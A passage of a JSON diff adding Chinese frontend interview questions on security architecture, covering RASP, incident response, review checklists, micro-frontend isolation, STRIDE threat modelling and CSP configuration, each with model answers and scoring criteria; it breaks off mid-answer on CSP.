+      "oralAnswer": "> 隐私合规要求前端在采集前告知并获取同意、只采最小必要数据、限制用途、设存储期限、加密传输、支持用户导出和删除。实践上要用 CMP 控制脚本加载、埋点 SDK 按同意状态开关、本地数据加密加 TTL、日志脱敏。\n\n---\n\n<a id=\"FB-31-SE-P-003\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-CO-P-003"
+    },
+    {
+      "id": "FB-31-SE-P-003",
+      "title": "什么是前端运行时应用自保护（RASP）？",
+      "type": "SE",
+      "level": "P",
+      "levelName": "深入",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "专家",
+        "架构师"
+      ],
+      "tags": [
+        "RASP",
+        "运行时保护",
+        "监控",
+        "攻击检测"
+      ],
+      "frequency": "low",
+      "duration": "7-10 分钟",
+      "description": "请解释前端 RASP 的概念、实现方式、优缺点，以及适用场景。",
+      "answer": "RASP（Runtime Application Self-Protection）是在应用运行时检测并阻断攻击的安全机制。前端 RASP 通过在 JS 运行时 Hook 关键 API，识别异常行为。\n\n实现方式：\n- **Hook 危险 API**：\n  - `eval`、`Function`、`setTimeout`、`setInterval`、`document.write`、`innerHTML`、`fetch`。\n- **监控异常输入输出**：\n  - 检测用户输入是否进入 DOM/执行上下文。\n  - 检测敏感数据是否被外发。\n- **行为基线**：\n  - 建立正常调用栈、域名、参数模式基线，偏离即告警。\n- **主动阻断**：\n  - 对疑似攻击调用抛出异常、清空输入、上报事件。\n\n优点：\n- 对未知攻击也有一定检测能力。\n- 不依赖静态规则，能发现绕过。\n\n缺点：\n- 性能开销，需要精确 Hook。\n- 可能被攻击者先执行代码后卸载 Hook。\n- 误报可能影响正常功能。\n\n适用场景：\n- 金融、支付、政务等高安全要求页面。\n- 作为 WAF/CSP 之后的纵深防御层。",
+      "scoring": "- 概念理解（30%）：运行时自保护\n- 实现方式（30%）：Hook、监控、基线、阻断\n- 优缺点（20%）：未知攻击、性能、误报、绕过\n- 适用场景（20%）：金融支付、纵深防御",
+      "mistakes": "- 把 RASP 当作唯一防线，忽略输入校验和 CSP。\n- Hook 过多导致页面性能显著下降。",
+      "followUps": "- 如何防止攻击者通过原型链污染绕过 RASP？\n- RASP 与 WAF 的区别和协同方式？",
+      "related": "- [FB-31-CD-P-001 如何设计前端安全 SDK](#FB-31-CD-P-001)",
+      "resources": "- [OWASP RASP](https://owasp.org/www-community/controls/Runtime_Application_Self-Protection)",
+      "oralAnswer": "> 前端 RASP 是在运行时 Hook eval、innerHTML、fetch 等危险 API，监控异常输入输出和行为基线，主动阻断攻击。优点是可能检测未知攻击，缺点是性能开销和可能被绕过。适合金融、支付等高安全场景，作为纵深防御层。\n\n---",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-SE-P-003"
+    },
+    {
+      "id": "FB-31-SD-R-001",
+      "title": "如何为大型企业设计前端安全架构？",
+      "type": "SD",
+      "level": "R",
+      "levelName": "架构",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "专家",
+        "架构师"
+      ],
+      "tags": [
+        "企业安全架构",
+        "SDL",
+        "零信任",
+        "CSP",
+        "纵深防御"
+      ],
+      "frequency": "high",
+      "duration": "10-15 分钟",
+      "description": "请从组织、流程、技术三个维度，为大型企业设计一套前端安全架构，覆盖开发、测试、上线、运营全生命周期。",
+      "answer": "企业前端安全架构应形成“人、流程、技术”三位一体的纵深防御体系。\n\n组织维度：\n- 设立安全团队/架构师，制定前端安全基线。\n- 每个业务团队设安全 Champion，负责落地与培训。\n- 建立漏洞响应小组（CSIRT）和 on-call 机制。\n\n流程维度：\n- **需求/设计**：威胁建模、隐私影响评估、安全评审。\n- **开发**：安全编码规范、代码评审 Checklist、Secret 扫描。\n- **测试**：SAST、DAST、依赖扫描、渗透测试。\n- **发布**：安全头配置、SRI、灰度、金丝雀。\n- **运营**：监控告警、事件响应、复盘改进、红蓝对抗。\n\n技术维度：\n- **基础层**：全站 HTTPS、HSTS、DNSSEC、WAF。\n- **应用层**：输出编码、CSP、CSRF Token、身份认证（SSO/MFA）。\n- **数据层**：敏感数据最小化、加密、脱敏、访问日志。\n- **运行层**：RASP、异常行为检测、CSP 报告、错误监控。\n- **治理层**：SBOM、资产测绘、统一安全 SDK、安全度量 Dashboard。\n\n关键指标：\n- 漏洞平均修复时间（MTTR）。\n- 高危漏洞数量趋势。\n- 安全扫描覆盖率与阻断率。\n- 安全培训覆盖率。",
+      "scoring": "- 维度完整性（30%）：组织、流程、技术\n- 生命周期覆盖（30%）：需求、开发、测试、发布、运营\n- 技术深度（30%）：纵深防御、零信任、监控、治理\n- 可落地性（10%）：指标、责任、工具链",
+      "mistakes": "- 只堆砌安全工具，没有流程和人员保障。\n- 安全要求脱离业务实际，导致团队抵触。",
+      "followUps": "- 如何在多 BU、多技术栈企业中统一安全基线？\n- 安全投入如何量化 ROI？",
+      "related": "- [FB-31-CP-R-002 构建组织级前端安全能力平台](#FB-31-CP-R-002)\n- [FB-31-CP-R-004 安全架构评审清单与 ADR](#FB-31-CP-R-004)",
+      "resources": "- [OWASP SAMM](https://owasp.org/www-project-samm/)",
+      "oralAnswer": "> 大企业前端安全要从组织、流程、技术三方面建体系。组织上设安全团队和安全 Champion；流程上做威胁建模、安全编码、SAST/DAST、灰度发布和事件响应；技术上 HTTPS、CSP、输出编码、零信任、RASP、SBOM、统一安全 SDK 多层防御。还要有 MTTR、漏洞趋势等指标衡量效果。\n\n---\n\n<a id=\"FB-31-CP-R-002\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-SD-R-001"
+    },
+    {
+      "id": "FB-31-CP-R-002",
+      "title": "如何构建组织级前端安全能力平台？",
+      "type": "CP",
+      "level": "R",
+      "levelName": "架构",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "专家",
+        "架构师"
+      ],
+      "tags": [
+        "安全平台",
+        "安全能力",
+        "治理",
+        "DevSecOps",
+        "SDL"
+      ],
+      "frequency": "medium",
+      "duration": "10-15 分钟",
+      "description": "请设计一个可供全公司前端团队复用的安全能力平台，说明其模块、接入方式与运营模式。",
+      "answer": "平台目标：降低业务团队安全建设成本，统一标准、工具、数据和响应。\n\n核心模块：\n1. **安全规范与模板**：\n   - 前端安全编码规范、Checklist、安全 ADR 模板。\n   - 项目初始化模板内置安全依赖与配置。\n2. **安全工具链**：\n   - 依赖扫描（npm audit、Snyk）。\n   - 静态扫描（ESLint 安全规则、Semgrep、CodeQL）。\n   - Secret 扫描（gitleaks、truffleHog）。\n   - 镜像/产物扫描。\n3. **安全 SDK/组件库**：\n   - XSS 转义、CSRF Token、请求封装、敏感数据处理。\n   - Vue/React 安全组件（SafeHTML、AuthGuard）。\n4. **配置中心**：\n   - 统一 CSP、安全头、Cookie 策略、白名单管理。\n   - 按环境/业务下发策略。\n5. **监控与响应**：\n   - CSP 违规、异常行为、漏洞情报接入。\n   - 一键创建漏洞工单、自动通知责任人。\n6. **度量与培训**：\n   - 安全 Dashboard、团队安全评分、漏洞趋势。\n   - 在线课程、攻防演练。\n\n接入方式：\n- CLI/Scaffold 初始化项目即集成。\n- CI 插件，失败阻断。\n- npm 包 + 框架插件。\n\n运营模式：\n- 平台团队负责维护工具链与规则库。\n- 业务团队负责接入与修复。\n- 安全团队制定基线、审计结果、推动改进。\n- 定期红蓝对抗和复盘。",
+      "scoring": "- 模块完整性（40%）：规范、工具链、SDK、配置、监控、培训\n- 接入方式（20%）：脚手架、CI、npm、插件\n- 运营模式（20%）：平台/业务/安全团队分工\n- 可扩展性（20%）：规则库、策略下发、数据打通",
+      "mistakes": "- 平台只建工具，不解决业务接入痛点。\n- 缺乏度量，无法持续改进。",
+      "followUps": "- 如何处理业务团队对安全扫描误报的抵触？\n- 平台安全规则如何版本化与灰度？",
+      "related": "- [FB-31-SD-R-001 大型企业前端安全架构设计](#FB-31-SD-R-001)\n- [FB-31-CP-R-004 安全架构评审清单与 ADR](#FB-31-CP-R-004)",
+      "resources": "- [OWASP DevSecOps](https://owasp.org/www-project-devsecops/)",
+      "oralAnswer": "> 组织级安全平台要统一规范、工具链、SDK、配置中心、监控和培训。通过脚手架、CI 插件、npm 包接入，平台团队维护，业务团队使用，安全团队定基线。关键是降低接入成本、量化度量、持续红蓝对抗。\n\n---\n\n<a id=\"FB-31-CP-R-003\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-CP-R-002"
+    },
+    {
+      "id": "FB-31-CP-R-003",
+      "title": "安全事件应急响应流程应该如何设计？",
+      "type": "CP",
+      "level": "R",
+      "levelName": "架构",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "专家",
+        "架构师"
+      ],
+      "tags": [
+        "应急响应",
+        "安全事件",
+        "流程",
+        "止血",
+        "复盘"
+      ],
+      "frequency": "high",
+      "duration": "10-15 分钟",
+      "description": "请设计一套前端安全事件应急响应流程，包括发现、定级、止血、修复、复盘等环节，并说明沟通机制。",
+      "answer": "应急响应流程（PDCA 变体）：\n1. **发现与上报**：\n   - 来源：监控告警、用户反馈、白帽报告、监管通报、扫描。\n   - 建立统一入口（邮件、IM 机器人、工单）。\n2. **确认与定级**：\n   - 复现漏洞，评估影响面、数据敏感度、利用难度。\n   - 定级：P0（线上重大数据泄露/资金损失）、P1（高危可主动利用）、P2（中危需配合）、P3（低危）。\n3. **止血**：\n   - 封禁 IP/账号、WAF 规则、回滚版本、关闭功能、强制登出、撤销 Token。\n   - 保留日志和现场，不破坏证据。\n4. **修复与验证**：\n   - 制定修复方案，开发验证，灰度发布。\n   - 复测确认漏洞闭合，回归相关功能。\n5. **通报与合规**：\n   - 内部通报影响范围、根因、修复计划。\n   - 如涉及用户数据泄露，按法律要求向监管和用户披露。\n6. **复盘与改进**：\n   - 5 Whys 分析根因。\n   - 更新规范、工具规则、培训案例。\n   - 衡量 MTTR、复发率。\n\n沟通机制：\n- 设立应急群/会议室，固定角色：指挥官、技术负责人、沟通负责人、法务/合规。\n- 对外口径统一，避免信息不一致。",
+      "scoring": "- 流程完整性（40%）：发现、定级、止血、修复、通报、复盘\n- 定级与止血（30%）：分级标准、快速止血\n- 沟通机制（20%）：角色、统一口径\n- 复盘改进（10%）：根因、规范更新、度量",
+      "mistakes": "- 未止血直接修复上线，导致持续被利用。\n- 应急群信息过载，缺乏统一指挥。",
+      "followUps": "- 如何在凌晨低人力情况下实现自动止血？\n- 数据泄露事件中如何评估是否需向监管报告？",
+      "related": "- [FB-31-CO-A-007 安全漏洞修复的标准流程](#FB-31-CO-A-007)\n- [FB-31-SD-R-001 大型企业前端安全架构设计](#FB-31-SD-R-001)",
+      "resources": "- [NIST Computer Security Incident Handling Guide](https://csrc.nist.gov/publications/detail/sp/800-61/rev-2/final)",
+      "oralAnswer": "> 应急响应流程包括发现上报、确认定级、快速止血、修复验证、通报合规、复盘改进。止血最关键，要保留日志。设立指挥官、技术、沟通、法务角色，统一口径。复盘用 5 Whys 找根因，更新规范和工具规则。\n\n---\n\n<a id=\"FB-31-CP-R-004\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-CP-R-003"
+    },
+    {
+      "id": "FB-31-CP-R-004",
+      "title": "安全架构评审清单与 ADR 应该怎么写？",
+      "type": "CP",
+      "level": "R",
+      "levelName": "架构",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "专家",
+        "架构师"
+      ],
+      "tags": [
+        "安全评审",
+        "ADR",
+        "架构决策",
+        "Checklist",
+        "威胁建模"
+      ],
+      "frequency": "medium",
+      "duration": "10-15 分钟",
+      "description": "请给出一份前端安全架构评审 Checklist，并说明如何用 ADR 记录关键安全决策。",
+      "answer": "安全架构评审 Checklist（前端视角）：\n- **身份与访问**：是否使用 SSO/MFA？Token 如何存储与刷新？权限是否后端校验？\n- **数据传输**：是否全站 HTTPS？HSTS？敏感接口是否加密/签名？\n- **输入输出**：是否统一输出编码？富文本如何处理？是否使用 DOMPurify？\n- **会话安全**：Cookie 是否 HttpOnly/Secure/SameSite？会话超时与登出设计？\n- **内容安全**：CSP 策略？SRI？X-Frame-Options？第三方脚本白名单？\n- **数据保护**：敏感数据是否最小化采集？本地存储是否加密/TTL？日志是否脱敏？\n- **供应链**：依赖是否锁定版本？是否定期 audit？构建镜像是否可信？\n- **可观测性**：是否有 CSP 报告、异常行为监控、错误上报？\n- **合规**：GDPR/个保法是否满足？Consent 机制？数据出境评估？\n- **应急响应**：是否有止血预案、联系人、复盘流程？\n\nADR（Architecture Decision Record）写法：\n- **标题**：如“采用 CSP nonce 策略允许 SSR 内联脚本”。\n- **背景**：问题与约束。\n- **决策**：选择方案及理由。\n- **影响**：对性能、开发、安全的影响。\n- **替代方案**：为什么不选其他方案。\n- **风险与缓解**：如 nonce 泄露风险及 rotation 策略。\n- **状态**：proposed/accepted/deprecated。",
+      "scoring": "- Checklist 覆盖（40%）：身份、传输、输入输出、会话、内容、数据、供应链、可观测、合规、应急\n- ADR 结构（30%）：背景、决策、影响、替代、风险\n- 落地意识（30%）：与 CI、培训、度量的结合",
+      "mistakes": "- Checklist 流于形式，评审时未结合具体业务风险。\n- ADR 只写结论，不写拒绝方案的理由。",
+      "followUps": "- 如何让评审 Checklist 不被业务团队视为负担？\n- ADR 应该由谁维护、何时更新？",
+      "related": "- [FB-31-SD-R-001 大型企业前端安全架构设计](#FB-31-SD-R-001)\n- [FB-31-CP-R-002 构建组织级前端安全能力平台](#FB-31-CP-R-002)",
+      "resources": "- [Michael Nygard ADR](https://cognitect.com/blog/2011/11/15/documenting-architecture-decisions)",
+      "oralAnswer": "> 安全评审清单要覆盖身份访问、HTTPS、输入输出编码、Cookie、CSP、SRI、敏感数据、供应链、监控、合规、应急。ADR 要记录背景、决策、影响、替代方案和风险缓解。关键是让评审结合业务威胁，而不是走形式。\n\n---\n\n<a id=\"FB-31-SD-R-002\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-CP-R-004"
+    },
+    {
+      "id": "FB-31-SD-R-002",
+      "title": "微前端场景下如何做好安全隔离？",
+      "type": "SD",
+      "level": "R",
+      "levelName": "架构",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "专家",
+        "架构师"
+      ],
+      "tags": [
+        "微前端",
+        "安全隔离",
+        "沙箱",
+        "CSP",
+        "子应用"
+      ],
+      "frequency": "medium",
+      "duration": "10-15 分钟",
+      "description": "在微前端架构中，主子应用、子应用之间可能存在安全边界。请设计安全隔离方案。",
+      "answer": "微前端安全风险：\n- 子应用 XSS 可能污染主应用全局对象、路由、DOM。\n- 子应用间共享依赖可能被恶意注入。\n- 子应用越权访问父应用或兄弟应用数据。\n- 子应用加载来源不可控，存在供应链风险。\n\n隔离方案：\n- **JS 沙箱**：\n  - Proxy 沙箱：隔离 `window` 对象变更，子应用卸载后还原。\n  - snapshot 沙箱：保存/恢复快照，适合不支持 Proxy 的环境。\n- **样式隔离**：Shadow DOM、CSS Scope、命名空间前缀。\n- **路由隔离**：主应用统一路由守卫，子应用只能注册自己的路径。\n- **通信隔离**：通过规定的事件总线/Props 通信，禁止直接访问子应用内部状态。\n- **加载隔离**：\n  - 子应用资源使用独立域名/子路径，CSP 单独配置。\n  - SRI 校验子应用入口 JS。\n  - 对不可信子应用使用 iframe + PostMessage。\n- **权限隔离**：\n  - 主应用统一鉴权，按子应用分发最小权限 Token。\n  - 子应用内按钮级权限由主应用下发，后端二次校验。\n\n监控与治理：\n- 子应用加载来源白名单。\n- 运行时检测全局变量污染、异常网络请求。\n- 子应用安全评分纳入发布门禁。",
+      "scoring": "- 风险识别（30%）：XSS、越权、供应链、全局污染\n- 隔离方案（40%）：JS 沙箱、样式、路由、通信、加载、权限\n- 治理措施（30%）：白名单、SRI、CSP、评分门禁",
+      "mistakes": "- 认为微前端天然隔离，忽略全局对象共享风险。\n- 子应用随意访问主应用全局状态。",
+      "followUps": "- iframe 微前端与 JS 沙箱微前端各适合什么场景？\n- 子应用独立部署后，如何防止版本回滚引入旧漏洞？",
+      "related": "- [FB-31-SD-R-001 大型企业前端安全架构设计](#FB-31-SD-R-001)\n- [FB-26-SE-R-027 微前端安全隔离](#FB-26-SE-R-027)",
+      "resources": "- [qiankun 沙箱实现](https://qiankun.umijs.org/)",
+      "oralAnswer": "> 微前端安全要用 JS 沙箱隔离 window、Shadow DOM 隔离样式、主应用统一路由和鉴权、子应用间通过事件总线通信。加载子应用用白名单、SRI、独立域名或 iframe，CSP 也要单独配。还要监控全局污染和异常请求。\n\n---\n\n<a id=\"FB-31-SD-R-003\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-SD-R-002"
+    },
+    {
+      "id": "FB-31-SD-R-003",
+      "title": "前后端安全边界应该如何划分？",
+      "type": "SD",
+      "level": "R",
+      "levelName": "架构",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "专家",
+        "架构师"
+      ],
+      "tags": [
+        "前后端边界",
+        "安全责任",
+        "鉴权",
+        "输入校验",
+        "纵深防御"
+      ],
+      "frequency": "medium",
+      "duration": "10-15 分钟",
+      "description": "请说明前端和后端在安全防护上的职责边界，并解释为什么某些防御必须两端同时做。",
+      "answer": "职责边界：\n| 安全领域 | 前端职责 | 后端职责 |\n|----------|----------|----------|\n| 输入校验 | 用户体验层校验（格式、长度、即时反馈） | 服务端最终校验（白名单、业务规则） |\n| 输出编码 | 展示时按上下文转义 | API 返回数据结构安全 |\n| 身份认证 | 引导登录、安全存储凭证、MFA 交互 | 签发/校验 Token、会话管理 |\n| 权限控制 | UI 层面隐藏无权限入口 | 接口/数据权限校验 |\n| CSRF | 配合 SameSite、Token 注入 | SameSite、Token 生成与校验 |\n| XSS | 输出编码、CSP、避免危险 API | 过滤/转义返回数据、CSP 头 |\n| 敏感数据 | 最小化采集、不持久化 | 加密存储、访问控制、审计 |\n| 日志审计 | 不上传敏感日志 | 服务端完整审计 |\n\n必须两端同时做的原因：\n- 前端代码可被绕过、禁用、反编译，不能作为安全最终防线。\n- 后端无法完全阻止用户发送恶意请求，需要前端减少误提交和暴露面。\n- 纵深防御：单点失守仍有其他防线。\n\n协作机制：\n- 统一安全接口规范（Token 位置、错误码、限流策略）。\n- 共享威胁模型和漏洞情报。\n- 共同制定安全基线和 SLA。",
+      "scoring": "- 边界清晰（40%）：能区分前后端各自职责\n- 两端协同（30%）：为什么必须都做\n- 纵深防御（30%）：多道防线、协作机制",
+      "mistakes": "- 前端做权限判断后后端不再校验。\n- 后端认为输入校验是前端的事，导致 API 被直接攻击。",
+      "followUps": "- 在 BFF 架构中，安全边界如何变化？\n- 如何防止前端绕过权限隐藏直接调用后端接口？",
+      "related": "- [FB-31-SD-R-001 大型企业前端安全架构设计](#FB-31-SD-R-001)\n- [FB-31-SD-R-002 微前端场景下如何做好安全隔离](#FB-31-SD-R-002)",
+      "resources": "- [OWASP Proactive Controls](https://owasp.org/www-project-proactive-controls/)",
+      "oralAnswer": "> 前端负责用户体验层校验、输出编码、凭证安全存储、MFA 交互和 UI 权限；后端负责最终校验、鉴权、会话、数据权限和审计。两者必须都做，因为前端可被绕过，后端无法阻止恶意请求。要建立统一规范、共享威胁模型，形成纵深防御。\n\n---\n\n<a id=\"FB-31-SS-R-001\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-SD-R-003"
+    },
+    {
+      "id": "FB-31-SS-R-001",
+      "title": "如何推动团队提升安全意识？",
+      "type": "SS",
+      "level": "R",
+      "levelName": "架构",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "专家",
+        "架构师"
+      ],
+      "tags": [
+        "安全意识",
+        "培训",
+        "文化建设",
+        "推动落地"
+      ],
+      "frequency": "medium",
+      "duration": "10-15 分钟",
+      "description": "作为安全负责人或架构师，你如何推动开发团队把安全要求落到日常工作中？",
+      "answer": "推动思路：**让安全变得可感知、可衡量、低门槛**。\n\n具体措施：\n- **建立共同语言**：\n  - 用真实 Case 讲解漏洞危害（如 XSS 盗取 Cookie、npm 恶意包）。\n  - 定期发布内部安全月报。\n- **工具左移**：\n  - 把安全扫描集成到 IDE/Pre-commit/CI，即时反馈，不增加额外流程。\n  - 提供自动修复建议（如 Dependabot、 Renovate）。\n- **量化指标**：\n  - 将漏洞数量、修复时长、扫描覆盖率纳入团队 OKR。\n  - 设立安全排行榜和奖励。\n- **降低接入成本**：\n  - 提供安全 SDK、脚手架模板、ADR 模板。\n  - 文档和 FAQ 覆盖常见场景。\n- **培训与演练**：\n  - 新员工安全培训、定期攻防演练、CTF。\n  - 邀请白帽做内部渗透测试并公开复盘。\n- **文化建设**：\n  - 领导层背书，明确安全是质量的一部分。\n  - 不惩罚发现漏洞的人，奖励主动报告和修复。\n\n应对抵触：\n- 先解决业务痛点（如扫描误报高则优化规则）。\n- 从高频、低风险问题入手，逐步建立信任。\n- 用数据说话，展示安全漏洞带来的真实损失。",
+      "scoring": "- 方法多样性（40%）：培训、工具、指标、文化\n- 降低门槛（30%）：工具左移、模板、自动修复\n- 推动策略（30%）：领导背书、数据说话、循序渐进",
+      "mistakes": "- 仅发规范文档，不配套工具和培训。\n- 对漏洞责任人处罚过重，导致隐瞒问题。",
+      "followUps": "- 如何平衡安全要求与交付速度？\n- 如果团队 leader 不重视安全怎么办？",
+      "related": "- [FB-31-CP-R-002 构建组织级前端安全能力平台](#FB-31-CP-R-002)\n- [FB-31-CP-R-003 安全事件应急响应流程](#FB-31-CP-R-003)",
+      "resources": "- [OWASP Security Culture](https://owasp.org/www-project-security-culture/)",
+      "oralAnswer": "> 推动安全意识要让安全可感知、可衡量、低门槛。具体做法有真实案例培训、把扫描集成到 CI/IDE、量化指标进 OKR、提供 SDK 和模板、定期攻防演练、领导背书。遇到抵触先解决误报等痛点，用数据说话，不惩罚报告者。\n<a id=\"FB-31-CO-B-009\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-SS-R-001"
+    },
+    {
+      "id": "FB-31-CO-B-009",
+      "title": "什么是威胁建模？前端为什么需要威胁建模？",
+      "type": "CO",
+      "level": "B",
+      "levelName": "基础",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "初级",
+        "高级"
+      ],
+      "tags": [
+        "CSP",
+        "XSS",
+        "SDL",
+        "Token",
+        "CSRF"
+      ],
+      "frequency": "medium",
+      "duration": "3-5 分钟",
+      "description": "什么是威胁建模？前端为什么需要威胁建模。",
+      "answer": "威胁建模（Threat Modeling）是在设计阶段系统性回答\"系统可能被谁、通过什么路径、以什么方式攻击\"的结构化方法，产出是威胁清单、安全需求和测试用例，而不是一份口号文档。\n\n标准流程（以微软方法为例）：\n1. **画数据流图（DFD）**：标出组件、数据流和信任边界（浏览器↔服务端、主应用↔第三方脚本、页面↔iframe）。\n2. **识别威胁**：对每条跨越信任边界的数据流，用 STRIDE 六类逐项过一遍，避免凭直觉遗漏整类威胁。\n3. **评估优先级**：按可能性×影响排序（可用 DREAD 或简单的高/中/低），不是所有威胁都要堵。\n4. **设计缓解措施**：每条威胁映射到具体控制项（输出编码、CSP、SameSite、鉴权）。\n5. **验证与迭代**：把威胁转化为安全测试用例，架构变更时重新建模。\n\n前端为什么需要威胁建模：\n- 前端是典型的\"不可信环境\"：URL 参数、postMessage、localStorage、第三方脚本、服务端返回的 JSON，都可能是攻击载荷。\n- 前端攻击面在扩大：微前端、WebAssembly、跨端容器让信任边界越来越多。\n- 一次存储型 XSS 的损失远大于一页建模文档的成本；建模发生在写代码之前，是修复成本最低的安全活动。\n\n落地形态：新功能设计评审时附一页威胁建模（DFD + 威胁表 + 缓解措施），作为 ADR 附件归档，评审通过才进入开发。",
+      "scoring": "- 定义准确（40%）\n- 说明前端场景（40%）\n- 举例说明（20%）\n\n---",
+      "mistakes": "- 把威胁建模当成渗透测试或上线前扫描——建模发生在设计阶段，目标是\"设计时就别引入威胁\"，而不是事后找漏洞。\n- 只对服务端 API 建模，忽略前端特有的输入面：URL 参数、postMessage 消息、第三方脚本、富文本渲染。\n- 建模产出停留在文档，没有转化为安全需求、评审 Checklist 条目和测试用例，评审完就归档吃灰。",
+      "followUps": "",
+      "related": "",
+      "resources": "",
+      "oralAnswer": "> 威胁建模是一种结构化方法，用于识别系统面临的潜在威胁并设计缓解措施。 前端需要威胁建模是因为现代前端涉及大量用户交互、第三方依赖、敏感数据和 API 调用，存在复杂的攻击面。\n\n---\n\n<a id=\"FB-31-CO-B-010\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-CO-B-009"
+    },
+    {
+      "id": "FB-31-CO-B-010",
+      "title": "解释 STRIDE 模型。",
+      "type": "CO",
+      "level": "B",
+      "levelName": "基础",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "初级",
+        "高级"
+      ],
+      "tags": [
+        "CSP",
+        "XSS",
+        "SDL",
+        "Token",
+        "CSRF"
+      ],
+      "frequency": "medium",
+      "duration": "3-5 分钟",
+      "description": "解释 STRIDE 模型。。",
+      "answer": "STRIDE 是微软提出的威胁分类模型，把威胁分为六类，每类对应一个需要保护的安全属性：\n\n| 缩写 | 威胁 | 违反的属性 | 前端示例 |\n|------|------|-----------|---------|\n| S - Spoofing | 伪装身份 | 认证 | 伪造或窃取 Cookie/JWT 冒充用户 |\n| T - Tampering | 篡改数据 | 完整性 | 无 HTTPS 时中间人改写响应注入脚本 |\n| R - Repudiation | 抵赖 | 不可否认性 | 用户否认提交过订单，系统无操作日志 |\n| I - Information Disclosure | 信息泄露 | 机密性 | 接口越权返回他人数据、sourcemap 泄露源码 |\n| D - Denial of Service | 拒绝服务 | 可用性 | 恶意脚本死循环卡死页面、刷爆接口配额 |\n| E - Elevation of Privilege | 权限提升 | 授权 | 篡改本地存储的角色字段，再直接调管理接口 |\n\n用法：威胁建模时对数据流图上每条跨越信任边界的流，逐项问\"这里能不能被 S/T/R/I/D/E\"。它的价值是穷举框架——纯头脑风暴容易漏掉整类威胁。\n\n两点注意：\n- STRIDE 是**威胁分类**，不是风险评估；排优先级要配合 DREAD 或 CVSS。\n- 六类都有对应的经典防御映射：Spoofing→认证、Tampering→完整性校验/HTTPS、Repudiation→审计日志、Info Disclosure→加密与最小授权、DoS→限流与配额、EoP→服务端鉴权。",
+      "scoring": "- 完整解释六项（60%）\n- 前端示例（30%）\n- 表达清晰（10%）\n\n---",
+      "mistakes": "- 只背出六个英文单词，映射不到前端场景，被追问\"你们系统里哪个点算 Tampering\"时答不上来。\n- 混淆 Tampering 和 Information Disclosure：一个是\"改数据\"一个是\"读数据\"，对应的防御（签名 vs 加密/授权）完全不同。\n- 把 STRIDE 当成漏洞扫描工具或测试方法，不知道它是设计阶段的结构化分析框架。",
+      "followUps": "",
+      "related": "",
+      "resources": "",
+      "oralAnswer": "> STRIDE 是六种威胁类型的缩写： - Spoofing：伪装 - Tampering：篡改 - Repudiation：抵赖 - Information Disclosure：信息泄露 - Denial of Service：拒绝服务 - Elevation of Privilege：权限提升\n\n---\n\n<a id=\"FB-31-CO-B-011\"></a>",
+      "sourceFile": "by-domain/31-security-architecture.md",
+      "url": "/interview-bank/by-domain/31-security-architecture#FB-31-CO-B-010"
+    },
+    {
+      "id": "FB-31-CO-B-011",
+      "title": "CSP 能解决什么问题？给出一个基本配置示例。",
+      "type": "CO",
+      "level": "B",
+      "levelName": "基础",
+      "domain": "31",
+      "domainName": "安全架构",
+      "domainIds": [
+        "31"
+      ],
+      "roles": [
+        "初级",
+        "高级"
+      ],
+      "tags": [
+        "CSP",
+        "XSS",
+        "SDL",
+        "Token",
+        "CSRF"
+      ],
+      "frequency": "medium",
+      "duration": "3-5 分钟",
+      "description": "CSP 能解决什么问题？给出一个基本配置示例。。",
+      "answer": "CSP 解决的核心问题是\"页面被注入了不该有的内容之后，限制它能干什么\"，是 XSS 的纵深防御层：\n\n1. **缓解 XSS**：即使攻击者注入了 `<script>`，来源不在白名单就不执行；禁掉内联脚本后，注入 HTML 也无法直接跑 JS。\n2. **限制数据外泄通道**：`connect-src` 限制 fetch/XHR 目标，`img-src` 限制用图片 URL 外传数据。\n3. **防点击劫持**：`frame-ancestors` 控制谁能 iframe 嵌入本页。\n4. **防混合内容**：`upgrade-insecure-requests` 自动把 http 子资源升级为 https。\n5. **约束危险行为**：`object-src 'none'` 禁插件，`base-uri` 防 `<base>` 标签劫持相对路径。\n\n基本配置示例（从严格开始，按报告逐步放宽）：\n\n```http\nContent-Security-Policy: default-src 'self'; script-src 'self' 'nonce-r4nd0m'; style-src 'self' 'unsafe-inline'; img-src 'self' data: https:; connect-src 'self' https://api.example.com; object-src 'none'; base-uri 'self'; frame-ancestors 'none'; report-uri /csp-report\n```\n\n配置解读：\n- `default-src 'self'` 是兜底，默认只许同源。\n- `script-src` 用 nonce 放行必需的内联脚本，是最关键的一条。\n- `style-src 'unsafe-inline'` 